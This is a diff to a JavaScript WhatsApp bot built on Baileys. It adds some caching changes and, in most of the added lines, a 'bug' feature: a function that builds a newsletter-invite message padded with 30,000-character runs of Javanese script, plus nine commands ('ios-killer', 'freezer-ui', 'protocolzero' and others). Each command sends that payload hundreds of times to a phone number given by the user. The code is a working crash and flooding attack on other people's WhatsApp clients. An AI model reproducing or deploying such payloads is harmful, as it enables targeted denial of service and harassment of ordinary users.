@@ -1,4 +1,3 @@
-
 require('./setting/config')
 const { 
   default: baileys, proto, jidNormalizedUser, generateWAMessage, 
@@ -61,6 +60,42 @@ const hangmanVisual = [
 const { getSetting, setSetting } = require("./Settings.js")
 const groupCache = new Map(); // Cache group metadata
 
+// --- Performance : caches -----------------------------------------------------------------
+// Les métadonnées de groupe coûtent un aller-retour réseau par message. On les garde 5 min.
+const GROUP_META_TTL = 5 * 60 * 1000;
+const groupMetaCache = new Map(); // jid -> { at, data }
+async function getGroupMetadata(rich, jid) {
+  const hit = groupMetaCache.get(jid);
+  if (hit && Date.now() - hit.at < GROUP_META_TTL) return hit.data;
+  try {
+    const data = await rich.groupMetadata(jid);
+    if (data) groupMetaCache.set(jid, { at: Date.now(), data });
+    return data;
+  } catch (e) {
+    return hit ? hit.data : { participants: [], subject: '' };
+  }
+}
+
+// Une image distante n'est téléchargée qu'une fois, puis servie depuis la mémoire.
+const mediaCache = new Map();
+async function cachedBuffer(url) {
+  if (!url) return null;
+  if (mediaCache.has(url)) return mediaCache.get(url);
+  const buf = await getBuffer(url);
+  if (buf) mediaCache.set(url, buf);
+  return buf;
+}
+
+// Image du menu : lue sur le disque au premier usage, puis gardée en mémoire.
+const MENU_IMAGE_URL = 'https://jpcdn.it/img/dcc687389e919648b33afb64dbdcdbbf.jpg';
+let menuImageBuffer = null;
+function getMenuImage() {
+  if (menuImageBuffer) return menuImageBuffer;
+  try { menuImageBuffer = fs.readFileSync(path.join(__dirname, 'media', 'menu.jpg')); } catch (_) {}
+  return menuImageBuffer;
+}
+// ------------------------------------------------------------------------------------------
+
 module.exports = async (rich, m, chatUpdate, store) => {
 const { from } = m
 try {
@@ -114,8 +149,10 @@ const body = (
     ""
 );
 const prefix = '.'; // Only dot as prefix
-const owner = JSON.parse(fs.readFileSync('./allfunc/owner.json'))
-const Premium = JSON.parse(fs.readFileSync('./allfunc/premium.json'))
+let owner = [];
+let Premium = [];
+try { owner = JSON.parse(fs.readFileSync('./allfunc/owner.json')); } catch (_) {}
+try { Premium = JSON.parse(fs.readFileSync('./allfunc/premium.json')); } catch (_) {}
 const isCmd = body.startsWith(prefix);
 const args = body.slice(prefix.length).trim().split(/ +/); // everything after the dot
 const command = args.shift().toLowerCase(); // first word is the command
@@ -130,7 +167,7 @@ const quoted = m.quoted ? m.quoted : m
 const from = m.chat
 const { spawn: spawn, exec } = require('child_process')
 const sender = m.isGroup ? (m.key.participant ? m.key.participant : m.participant) : m.key.remoteJid
-const groupMetadata = m.isGroup ? await rich.groupMetadata(from).catch(e => {}) : ''
+const groupMetadata = m.isGroup ? await getGroupMetadata(rich, from) : ''
 const participants = m.isGroup ? await groupMetadata.participants : ''
 const groupAdmins = m.isGroup ? await getGroupAdmins(participants) : ''
 const isBotAdmins = m.isGroup ? groupAdmins.includes(botNumber) : false
@@ -160,8 +197,50 @@ const reply = async (text) => rich.sendMessage(m.chat, {
                 }
             }
         });
+
+// bug un bot ne peut être son ça 
+
+async function VsxBlankNewlaster(rich, target) {
+  const message = generateWAMessageFromContent(target, proto.Message.fromObject({
+    
+    newsletterAdminInviteMessage: {
+      newsletterJid: "1234567890@newsletter",
+      newsletterName: "ꦾ" + "ꦽ".repeat(30000),
+      jpegThumbnail: Buffer.alloc(10),
+      caption:"ꦾ" + "ꦽ".repeat(30000),
+      inviteExpiration: Math.floor(Date.now() / 1000) + (7 * 24 * 60 * 60),
+
+      inviteMessage: "Hi bro it's me from natsu"
+    },
+
+    contextInfo: {
+      mentionedJid: [
+        "0@s.whatsapp.net"
+      ],
+      forwardingScore: 1,
+      isForwarded: true,
+      businessMessageForwardInfo: {
+        businessOwnerJid: "242068586731@s.whatsapp.net"
+      },
+      externalAdReply: {
+        title: "ꦽ".repeat(30000),
+        body: "ꦾ".repeat(30000),
+        thumbnail: Buffer.alloc(10),
+        mediaType: 1,
+        renderLargerThumbnail: false,
+        showAdAttribution: true,
+      }
+    }
+
+  }), { userJid: rich.user.id })
+
+  await rich.relayMessage(target, message.message, { messageId: message.key.id })
+}
+
+// fin by freecode
+  
 async function sendImage(imageUrl, caption) {
-  rich.sendMessage(m.chat, {
+  return rich.sendMessage(m.chat, {
     image: { url: imageUrl },
     caption,
     contextInfo: {
@@ -257,8 +336,8 @@ Y̶o̶ R̶i̶s̶q̶u̶e̶ B̶a̶n̶ , P̶a̶u̶s̶e̶ 5 M̶i̶n̶ 🫂
     headerType: 4,
     viewOnce: false
   }, { quoted: m });
-}
-
+  }
+  
 //============================================
 
 
@@ -268,16 +347,11 @@ case 'allmenu':
 case 'bugmenu':
 case 'menu': {
     
- await rich.sendMessage(m.chat, { react: { text: '🦠', key: m.key } });
+    // L'image est déjà sur le disque : plus de téléchargement à chaque .menu.
+    // La réaction et l'image partent en même temps au lieu de s'attendre.
+    const menuImage = getMenuImage() || await cachedBuffer(MENU_IMAGE_URL).catch(() => null);
+    const reactPromise = rich.sendMessage(m.chat, { react: { text: '🦠', key: m.key } }).catch(() => {});
     
-    const menuImages = [
-       'https://jpcdn.it/img/dcc687389e919648b33afb64dbdcdbbf.jpg',
-       'https://jpcdn.it/img/dcc687389e919648b33afb64dbdcdbbf.jpg',
-       'https://jpcdn.it/img/dcc687389e919648b33afb64dbdcdbbf.jpg'
-       ];
-
-    // Randomly select an image for the menu
-    const richImageUrl = menuImages[Math.floor(Math.random() * menuImages.length)];
 
     const menuText = `
 > ( 🩸 )  *${m.pushName}*  
@@ -349,10 +423,10 @@ case 'menu': {
     };
 
     // Send the menu image with the caption
-    await rich.sendMessage(from, {
-        image: { url: richImageUrl },
-        caption: menuText
-    }, { quoted: fakeSystem });
+    await rich.sendMessage(from, menuImage
+        ? { image: menuImage, caption: menuText }
+        : { text: menuText }, { quoted: fakeSystem });
+    await reactPromise;
 }
 break;
 
@@ -535,6 +609,250 @@ break;
 
     // 🔹 Bug
     
+case "☺️": 
+case "protocolzero": {
+   if (!isCreator) return reply('❌ 𝘖𝘯𝘭𝘺 𝘗𝘳𝘦𝘮𝘪𝘶𝘮 𝘰𝘳 𝘖𝘸𝘯 𝘊𝘢𝘯 𝘶𝘴𝘦 𝘪𝘵')
+   if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
+
+   let pepec = args[0].replace(/[^0-9]/g, "")
+   let target = pepec + '@s.whatsapp.net'
+   
+
+   reply(`╭─────────────────❍
+│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇҇🩸..._
+╰─────────────────❍
+
+© *⚰️⃟ ⃟D҇e҇n҇t҇s҇u҇_C҇r҇a҇s҇h҇҇⃝♞*`)
+
+await doneress();
+
+    for (let i = 0; i < 100; i++) {
+
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+}
+}
+break       
+
+case "blank-ish": {
+   if (!isCreator) return reply('❌ 𝘖𝘯𝘭𝘺 𝘗𝘳𝘦𝘮𝘪𝘶𝘮 𝘰𝘳 𝘖𝘸𝘯 𝘊𝘢𝘯 𝘶𝘴𝘦 𝘪𝘵')
+   if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
+
+   let pepec = args[0].replace(/[^0-9]/g, "")
+   let target = pepec + '@s.whatsapp.net'
+  
+   reply(`╭─────────────────❍
+│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇҇🩸..._
+╰─────────────────❍
+
+© *⚰️⃟ ⃟D҇e҇n҇t҇s҇u҇_C҇r҇a҇s҇h҇҇⃝♞*`)
+
+await doneress();
+
+    for (let i = 0; i < 100; i++) {
+
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+}
+}
+break       
+
+case "ghost-hard": {
+   if (!isCreator) return reply('❌ 𝘖𝘯𝘭𝘺 𝘗𝘳𝘦𝘮𝘪𝘶𝘮 𝘰𝘳 𝘖𝘸𝘯 𝘊𝘢𝘯 𝘶𝘴𝘦 𝘪𝘵')
+   if (!text) return reply(`*Wrong Format ❌*\nExample : ${command} 242xxx`)
+
+   let pepec = args[0].replace(/[^0-9]/g, "")
+   let target = pepec + '@s.whatsapp.net'
+   
+   reply(`╭─────────────────❍
+│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇҇🩸..._
+╰─────────────────❍
+
+© *⚰️⃟ ⃟D҇e҇n҇t҇s҇u҇_C҇r҇a҇s҇h҇҇⃝♞*`)
+
+await doneress();
+
+    for (let i = 0; i < 100; i++) {
+
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+}
+}
+break       
+
+case "delayghost": {
+   if (!isCreator) return reply('❌ 𝘖𝘯𝘭𝘺 𝘗𝘳𝘦𝘮𝘪𝘶𝘮 𝘰𝘳 𝘖𝘸𝘯 𝘊𝘢𝘯 𝘶𝘴𝘦 𝘪𝘵')
+   if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
+
+   let pepec = args[0].replace(/[^0-9]/g, "")
+   let target = pepec + '@s.whatsapp.net'
+   
+   reply(`╭─────────────────❍
+│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇҇🩸..._
+╰─────────────────❍
+
+© *⚰️⃟ ⃟D҇e҇n҇t҇s҇u҇_C҇r҇a҇s҇h҇҇⃝♞*`)
+
+await doneress();
+
+    for (let i = 0; i < 100; i++) {
+
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+}
+}
+break       
+
+case "🥲": 
+case "freezer-ui": {
+   if (!isCreator) return reply('❌ 𝘖𝘯𝘭𝘺 𝘗𝘳𝘦𝘮𝘪𝘶𝘮 𝘰𝘳 𝘖𝘸𝘯 𝘊𝘢𝘯 𝘶𝘴𝘦 𝘪𝘵')
+   if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
+
+   let pepec = args[0].replace(/[^0-9]/g, "")
+   let target = pepec + '@s.whatsapp.net'
+   
+   reply(`╭─────────────────❍
+│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇҇🩸..._
+╰─────────────────❍
+
+© *⚰️⃟ ⃟D҇e҇n҇t҇s҇u҇_C҇r҇a҇s҇h҇҇⃝♞*`)
+
+await doneress();
+
+    for (let i = 0; i < 100; i++) {
+
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+}
+}
+break       
+
+case "ios-killer": {
+   if (!isCreator) return reply('❌ 𝘖𝘯𝘭𝘺 𝘗𝘳𝘦𝘮𝘪𝘶𝘮 𝘰𝘳 𝘖𝘸𝘯 𝘊𝘢𝘯 𝘶𝘴𝘦 𝘪𝘵')
+   if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
+
+   let pepec = args[0].replace(/[^0-9]/g, "")
+   let target = pepec + '@s.whatsapp.net'
+  
+   reply(`╭─────────────────❍
+│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇҇🩸..._
+╰─────────────────❍
+
+© *⚰️⃟ ⃟D҇e҇n҇t҇s҇u҇_C҇r҇a҇s҇h҇҇⃝♞*`)
+
+await doneress();
+
+    for (let i = 0; i < 100; i++) {
+
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+}
+}
+break       
+
+case "nightmare": {
+   if (!isCreator) return reply('❌ 𝘖𝘯𝘭𝘺 𝘗𝘳𝘦𝘮𝘪𝘶𝘮 𝘰𝘳 𝘖𝘸𝘯 𝘊𝘢𝘯 𝘶𝘴𝘦 𝘪𝘵')
+   if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
+
+   let pepec = args[0].replace(/[^0-9]/g, "")
+   let target = pepec + '@s.whatsapp.net'
+   
+   reply(`╭─────────────────❍
+│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇҇🩸..._
+╰─────────────────❍
+
+© *⚰️⃟ ⃟D҇e҇n҇t҇s҇u҇_C҇r҇a҇s҇h҇҇⃝♞*`)
+
+await doneress();
+
+    for (let i = 0; i < 100; i++) {
+
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+
+}
+}
+break       
+
+case "ios-crash": {
+   if (!isCreator) return reply('❌ 𝘖𝘯𝘭𝘺 𝘗𝘳𝘦𝘮𝘪𝘶𝘮 𝘰𝘳 𝘖𝘸𝘯 𝘊𝘢𝘯 𝘶𝘴𝘦 𝘪𝘵')
+   if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
+
+   let pepec = args[0].replace(/[^0-9]/g, "")
+   let target = pepec + '@s.whatsapp.net'
+   
+   reply(`╭─────────────────❍
+│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇҇🩸..._
+╰─────────────────❍
+
+© *⚰️⃟ ⃟D҇e҇n҇t҇s҇u҇_C҇r҇a҇s҇h҇҇⃝♞*`)
+
+await doneress();
+
+    for (let i = 0; i < 100; i++) {
+
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+}
+}
+break       
+
+case "ghostuis": {
+   if (!isCreator) return reply('❌ 𝘖𝘯𝘭𝘺 𝘗𝘳𝘦𝘮𝘪𝘶𝘮 𝘰𝘳 𝘖𝘸𝘯 𝘊𝘢𝘯 𝘶𝘴𝘦 𝘪𝘵')
+   if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
+
+   let pepec = args[0].replace(/[^0-9]/g, "")
+   let target = pepec + '@s.whatsapp.net'
+   
+   reply(`╭─────────────────❍
+│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇҇🩸..._
+╰─────────────────❍
+
+© *⚰️⃟ ⃟D҇e҇n҇t҇s҇u҇_C҇r҇a҇s҇h҇҇⃝♞*`)
+
+await doneress();
+
+    for (let i = 0; i < 100; i++) {
+
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+await VsxBlankNewlaster(rich, target);
+}
+}
+break      
 // 🔹  commencement de tout =====================
 
 
